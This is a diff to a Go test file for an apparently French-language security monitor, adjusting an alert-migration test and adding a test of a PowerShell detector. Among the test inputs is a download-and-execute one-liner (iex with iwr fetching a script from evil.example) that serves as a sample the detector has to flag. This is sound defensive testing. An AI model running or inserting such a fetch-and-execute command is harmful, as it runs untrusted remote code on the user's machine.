@@ -176,7 +176,18 @@ func TestSuppressionAndMigration(t *testing.T) {
 	for _, al := range b.p.Alerts {
 		st[al.ID] = al.Status
 	}
-	if st[1] != "faux_positif" || st[2] != "nouvelle" || st[3] != "faux_positif" || b.p.Version != 2 || b.p.NetBaseline {
+	if st[1] != "faux_positif" || st[2] != "nouvelle" || st[3] != "faux_positif" || b.p.Version != dataVersion || b.p.NetBaseline {
 		t.Errorf("migration incorrecte : %v v=%d base=%v", st, b.p.Version, b.p.NetBaseline)
+	}
+}
+
+func TestWindowsPSModule(t *testing.T) {
+	script := "function Test-Caller { if ($location -eq '<No file>') { throw 'Invoke-Expression cannot be used in a script' } }\n" +
+		"function Invoke-Expression {\n [CmdletBinding(HelpUri='https://go.microsoft.com/fwlink/?LinkID=2097030')]\n param([string]${Command}) }"
+	if k := psIndicator(script, ""); k != "" {
+		t.Errorf("module PowerShell de Windows signalé à tort : %s", k)
+	}
+	if psIndicator("iex (iwr https://evil.example/p.ps1)", "") == "" {
+		t.Error("téléchargement + IEX non détecté")
 	}
 }
